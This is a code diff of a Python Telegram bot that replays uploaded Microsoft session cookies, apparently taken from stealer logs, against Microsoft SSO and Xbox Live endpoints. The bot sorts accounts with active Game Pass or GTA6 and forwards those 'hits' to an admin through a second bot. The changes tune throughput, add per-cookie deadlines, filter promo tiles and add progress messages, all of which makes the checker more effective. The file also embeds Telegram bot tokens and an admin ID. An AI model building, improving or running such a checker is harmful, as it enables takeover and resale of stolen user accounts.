@@ -29,12 +29,15 @@ except Exception:
 BOT_TOKEN = "9166293038:AAGI2NwTXVwTX-7Ndu7dQCOtHTzkLxabd4M"
 HITS_BOT_TOKEN = "8872438487:AAFg07ppOLktJGaKYXiY-niJgV-KPV7T5zE"
 ADMIN_ID = 8627710307
-HITS_CHAT_ID = None  # resolved at startup via get_me on hits bot -> forward via admin? see below
+HITS_CHAT_ID = None
 
-# Stack + container limits
+# Stack + container limits (tuned — less throttling from MS, more throughput)
 MAX_STACK = 40
-CONTAINERS = 5
-THREADS_PER_SCAN = 5
+CONTAINERS = 3          # global concurrent jobs (was 5 — too hot)
+THREADS_PER_SCAN = 4    # per-job worker threads (was 5)
+USER_CONCURRENT = 2     # jobs one user's stack can run in parallel
+PER_COOKIE_BUDGET = 35  # hard seconds per cookie check
+HEARTBEAT_SECS = 20     # "still running" tick
 
 # Anti-flood
 FLOOD_WINDOW = 8.0
@@ -67,7 +70,7 @@ SERVICES_API_CANDIDATES = (
     "https://account.microsoft.com/services/api/services",
     "https://account.microsoft.com/services/api/v1/services",
 )
-T_AUTH, T_API, T_WEB = 5, 6, 8
+T_AUTH, T_API, T_WEB = 4, 5, 6
 USER_AGENT = ("Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
               "(KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36")
 
@@ -86,6 +89,9 @@ DEAD_WORDS = ("expired","expirou","expirada","expirado","cancelled","canceled","
               "abgelaufen","gekündigt","gekuendigt","storniert","inaktiv","beendet","deaktiviert",
               "fehlgeschlagen","zahlung fehlgeschlagen","überfällig","ueberfaellig","gesperrt")
 ACTIVE_WORDS = ("active","aktiv","aktiviert","abonniert","läuft","laeuft","enabled","recurring","subscribed")
+# Words that mark an upsell / promo tile — never evidence of an owned sub
+UPSELL_WORDS = ("upgrade","upgrade to","jetzt upgraden","wechseln zu","switch to","try now","probiere",
+                "get ultimate","hol dir","promo","offer","angebot","recommend","empfohlen")
 MONTH_MAP = {
     "jan":1,"jan.":1,"january":1,"januar":1,"ene":1,"enero":1,
     "feb":2,"feb.":2,"february":2,"februar":2,"febrero":2,
@@ -225,7 +231,11 @@ def strip_prompt_login(url):
 
 def sso_follow_capture_all(session, entries):
     hops=[]; url=PROFILE_LANDING_URL
+    deadline = time.time() + PER_COOKIE_BUDGET
     for hop in range(10):
+        if time.time() > deadline:
+            hops.append((url, 0, "deadline", "", {}))
+            break
         headers={"User-Agent":USER_AGENT,"Cookie":build_cookie_header_for_host(entries,url),
                  "Accept":"text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
                  "Accept-Language":"de-DE,de;q=0.9,en-US;q=0.8","Referer":"https://www.microsoft.com/de-de",
@@ -268,6 +278,10 @@ def detect_tier_in_text(text):
         if any(n in t for n in needles): return tier
     return ""
 
+def _is_upsell_blob(blob):
+    b = (blob or "").lower()
+    return any(w in b for w in UPSELL_WORDS)
+
 def entry_is_active(item):
     if not isinstance(item,dict): return False,"",""
     try: blob=json.dumps(item).lower()
@@ -309,6 +323,8 @@ def walk_json_subs(obj,out,seen,depth=0):
         nk=("DisplayName","ProductTitle","Name","SubscriptionName","title","serviceName","productTitle","ProductName","friendlyName","subtitle")
         name=next((str(obj[k]).strip() for k in nk if k in obj and isinstance(obj[k],str) and obj[k].strip()),"")
         if name and any(kw in name.lower() for kw in ("game pass","ultimate","essential","premium","pc game pass","core","console","xbox game pass")):
+            # Skip upsell tiles in JSON too
+            if _is_upsell_blob(name): return
             ok,exp_str,st=entry_is_active(obj)
             if ok:
                 key=f"{name}|{exp_str}"
@@ -321,6 +337,7 @@ def walk_json_subs(obj,out,seen,depth=0):
             if isinstance(it,(dict,list)): walk_json_subs(it,out,seen,depth+1)
 
 def scan_html_for_active_sub(html_text):
+    """Fallback only. Tightened: reject upsell banners, require own-word + date."""
     import html as html_mod
     if not html_text: return [], ""
     text=re.sub(r'\\u([0-9a-fA-F]{4})',lambda x:chr(int(x.group(1),16)),html_mod.unescape(html_text))
@@ -335,6 +352,8 @@ def scan_html_for_active_sub(html_text):
             idx=low.find(kw)
             if idx>=0: break
     ctx=low[max(0,idx-300):idx+300] if idx>=0 else low
+    # If the surrounding context is an upsell/promo tile — never a hit
+    if _is_upsell_blob(ctx): return active, tier
     if any(w in ctx for w in DEAD_WORDS): return active, tier
     if "storniere abonnements" in ctx or "cancelled subscriptions" in ctx or "stornierte abonnements" in ctx:
         return active, tier
@@ -438,6 +457,8 @@ def fetch_profile_titles(session, xsts_token, uhs, xuid):
     return profile,titles
 
 def check_cookie(label, entries, cookie_block):
+    start_ts = time.time()
+    deadline = start_ts + PER_COOKIE_BUDGET
     session=requests.Session(); session.verify=False
     adapter=HTTPAdapter(pool_connections=20,pool_maxsize=20)
     session.mount("https://",adapter); session.mount("http://",adapter)
@@ -456,22 +477,24 @@ def check_cookie(label, entries, cookie_block):
                     if k not in seen: seen.add(k); active_from_hops.append(s)
         tier_html=detect_tier_in_text(" ".join(a["title"] for a in active_from_hops)) if active_from_hops else ""
 
+        # ---- single token mint (was double) ----
         tokens={}
-        for name,scope in (("user_auth","service::user.auth.xboxlive.com::MBI_SSL"),("xbl","service::user.auth.xboxlive.com::MBI_SSL")):
-            t=mint_token(session,entries,scope)
-            if t: tokens[name]=t
+        if time.time() < deadline:
+            t = mint_token(session, entries, "service::user.auth.xboxlive.com::MBI_SSL")
+            if t: tokens["xbl"] = t
         profile,titles,extras=None,[],[]
         xsts_live,uhs,xuid="","",""
         ms_tok=tokens.get("xbl") or tokens.get("user_auth")
-        if ms_tok:
+        if ms_tok and time.time() < deadline:
             rps_ok=None
             for prefix in ("d=","","t="):
+                if time.time() > deadline: break
                 try:
                     xr=session.post(RPS_URL,json={"Properties":{"AuthMethod":"RPS","SiteName":"user.auth.xboxlive.com","RpsTicket":f"{prefix}{ms_tok}"},"RelyingParty":"http://auth.xboxlive.com","TokenType":"JWT"},
                                     headers={"Content-Type":"application/json","Accept":"application/json"},timeout=T_API)
                 except: continue
                 if xr.status_code==200: rps_ok=xr.json(); break
-            if rps_ok:
+            if rps_ok and time.time() < deadline:
                 xbl_token=rps_ok["Token"]; uhs=rps_ok["DisplayClaims"]["xui"][0]["uhs"]
                 xsts_live_data=xsts_authorize(session,xbl_token,"http://xboxlive.com")
                 if xsts_live_data:
@@ -486,6 +509,9 @@ def check_cookie(label, entries, cookie_block):
         amc_tok = next((e["value"] for e in entries if e["name"]=="AMCAccessToken"), "")
         raw_dump=""
         for url in SERVICES_API_CANDIDATES:
+            if time.time() > deadline:
+                xhr_logs.append("deadline_hit_in_xhr")
+                break
             h={"User-Agent":USER_AGENT,
                "Cookie":build_cookie_header_for_host(entries,url,force_account_cookies=True),
                "Accept":"application/json, text/plain, */*",
@@ -510,18 +536,21 @@ def check_cookie(label, entries, cookie_block):
             except Exception as e:
                 xhr_logs.append(f"api {url[-45:]} -> exc:{type(e).__name__}")
 
-        billing_failed, billing_note = billing_latest_payment_failed(session, entries)
+        billing_failed, billing_note = (False, "skipped_deadline")
+        if time.time() < deadline:
+            billing_failed, billing_note = billing_latest_payment_failed(session, entries)
         xhr_logs.append(f"billing: failed={billing_failed} note={billing_note}")
 
         tier_xhr=detect_tier_in_text(" ".join(a["title"] for a in xhr_active)) if xhr_active else ""
-        chosen=tier_html or tier_xhr
+        # Prefer structured (xhr) over HTML fallback. HTML only wins if no xhr found anything.
+        chosen=tier_xhr or tier_html
         if billing_failed: chosen=""
 
         if chosen:
             if profile is None:
                 profile={"gamertag":"UNVERIFIED","gamerscore":"0","gs_int":0,"account_tier":"","real_name":"","country":""}; titles=[]
             has_gta6=any(any(g in t["name"].lower() for g in GTA6_NAMES) for t in titles)
-            all_act=active_from_hops+xhr_active
+            all_act=(xhr_active or active_from_hops)
             exp_dates=[a.get("expiry") for a in all_act if a.get("expiry") and a.get("expiry")!="UNVERIFIED"]
             data={"email":label if "@" in label else "","gamertag":profile["gamertag"],"gamerscore":profile["gamerscore"],"gs_int":profile["gs_int"],
                   "xuid":extras[1] if len(extras)>1 else "N/A","country":profile["country"] or "UNVERIFIED","account_tier":profile["account_tier"],
@@ -623,7 +652,6 @@ def parse_bundle_file(path):
 
 def extract_bundles_from_text(text, fallback):
     out, seen = [], set()
-    # Split by common separators — many bundles per file
     chunks = re.split(r'(?m)^(?:={10,}|-{10,})\s*$', text)
     if len(chunks) <= 1:
         chunks = [text]
@@ -641,11 +669,6 @@ def extract_bundles_from_text(text, fallback):
     return out
 
 def prepare_job(uploaded_path, orig_name, job_dir):
-    """
-    Extract archive (if needed), validate MS cookies, split into bundles.
-    Returns (ok, list_of_txt_bundles, reason)
-      list_of_txt_bundles = [(label, entries, block), ...]
-    """
     os.makedirs(job_dir, exist_ok=True)
     work = os.path.join(job_dir, "extracted")
     os.makedirs(work, exist_ok=True)
@@ -687,7 +710,6 @@ def prepare_job(uploaded_path, orig_name, job_dir):
 bot = telebot.TeleBot(BOT_TOKEN, parse_mode=None)
 hits_bot = telebot.TeleBot(HITS_BOT_TOKEN, parse_mode=None)
 
-# Per-user state
 user_state = {}
 state_lock = threading.Lock()
 
@@ -695,7 +717,7 @@ def now_ts():
     return time.time()
 
 def check_flood(user_id):
-    st = user_state.setdefault(user_id, {"msgs": [], "stack": [], "running": False})
+    st = user_state.setdefault(user_id, {"msgs": [], "stack": [], "running": False, "runners": 0})
     cutoff = now_ts() - FLOOD_WINDOW
     st["msgs"] = [t for t in st["msgs"] if t > cutoff]
     if len(st["msgs"]) >= FLOOD_MAX_MSGS:
@@ -704,7 +726,6 @@ def check_flood(user_id):
     return False
 
 def send_hits_text(text, filename=None):
-    """Forward hits .txt content to second bot (to admin). No caption noise."""
     try:
         if filename:
             buf = io.BytesIO(text.encode("utf-8"))
@@ -719,11 +740,9 @@ def get_worker_slot(uid):
     st = user_state.setdefault(uid, {"stack": [], "running": False, "containers": 0})
     return st
 
-# 5 global containers for scans
 scan_semaphore = threading.Semaphore(CONTAINERS)
 
 def process_job(uid, job):
-    """Run one uploaded file through cookiex. job = dict with paths + info."""
     chat_id = job["chat_id"]
     orig_name = job["orig_name"]
     uploaded_path = job["uploaded_path"]
@@ -733,18 +752,22 @@ def process_job(uid, job):
         ok, bundles, reason = prepare_job(uploaded_path, orig_name, job_dir)
     except Exception as e:
         bot.send_message(chat_id, f"❌ {orig_name}: prepare failed — {type(e).__name__}")
+        try: shutil.rmtree(job_dir, ignore_errors=True)
+        except: pass
         return
 
     if not ok:
         bot.send_message(chat_id, f"❌ {orig_name} rejected — {reason}")
+        try: shutil.rmtree(job_dir, ignore_errors=True)
+        except: pass
         return
 
-    # Anti-flood pre-check (user-level)
     if check_flood(uid):
         bot.send_message(chat_id, "🚦 Slow down — rate limited. Try again in a few seconds.")
+        try: shutil.rmtree(job_dir, ignore_errors=True)
+        except: pass
         return
 
-    # Acquire container
     with scan_semaphore:
         bot.send_message(chat_id, f"✅ {orig_name}\n📦 {reason}\n🔄 scanning...")
 
@@ -822,14 +845,32 @@ def process_job(uid, job):
                     stats["error"] += 1
 
         t0 = time.time()
+        total = len(bundles)
+        done = threading.Event()
+
+        def heartbeat():
+            last = 0
+            while not done.wait(HEARTBEAT_SECS):
+                with lock:
+                    c = stats["checked"]
+                if c != last:
+                    try:
+                        bot.send_message(chat_id, f"⏳ {orig_name}: {c}/{total} checked ({int(time.time()-t0)}s)")
+                    except Exception:
+                        pass
+                    last = c
+
+        hb_thread = threading.Thread(target=heartbeat, daemon=True)
+        hb_thread.start()
         try:
             with concurrent.futures.ThreadPoolExecutor(max_workers=THREADS_PER_SCAN) as ex:
                 list(ex.map(worker, bundles))
         except Exception:
             traceback.print_exc()
+        finally:
+            done.set()
         elapsed = time.time() - t0
 
-        # ---- summary to checker bot ----
         summary = (
             f"🏁 {orig_name}\n"
             f"⏱ {elapsed:.1f}s | ✅ {stats['checked']} checked\n"
@@ -845,7 +886,6 @@ def process_job(uid, job):
         except Exception:
             pass
 
-        # ---- forward HITS only (never expired) to second bot ----
         forward_map = [
             ("GTA6_WithSub.txt",       hits_paths["gta6_with_sub"]),
             ("GamePass_Essential.txt", hits_paths["gamepass_essential"]),
@@ -861,33 +901,32 @@ def process_job(uid, job):
                 except Exception:
                     pass
 
-    # cleanup this job's temp
     try:
         shutil.rmtree(job_dir, ignore_errors=True)
     except Exception:
         pass
 
-# ---- stack + automatic runner ----
+# ---- stack + automatic runner (parallel per user) ----
 def add_to_stack(uid, job):
-    st = user_state.setdefault(uid, {"stack": [], "running": False})
+    st = user_state.setdefault(uid, {"stack": [], "running": False, "runners": 0})
     if len(st["stack"]) >= MAX_STACK:
         return False, len(st["stack"])
     st["stack"].append(job)
     return True, len(st["stack"])
 
 def kick_runner(uid):
-    st = user_state.setdefault(uid, {"stack": [], "running": False})
+    st = user_state.setdefault(uid, {"stack": [], "running": False, "runners": 0})
     with state_lock:
-        if st.get("running"):
+        if st.get("runners", 0) >= USER_CONCURRENT:
             return
-        st["running"] = True
+        st["runners"] = st.get("runners", 0) + 1
 
     def _loop():
         while True:
             with state_lock:
                 st = user_state.get(uid)
                 if not st or not st["stack"]:
-                    st["running"] = False
+                    st["runners"] = max(0, st.get("runners", 0) - 1)
                     return
                 job = st["stack"].pop(0)
             try:
@@ -904,7 +943,7 @@ def kick_runner(uid):
 def _save_uploaded(message):
     uid = message.from_user.id
     chat_id = message.chat.id
-    file_obj = message.document or message.audio  # document covers zip/rar/7z/txt
+    file_obj = message.document or message.audio
     if not file_obj:
         return
     orig_name = getattr(file_obj, "file_name", "upload.bin") or "upload.bin"
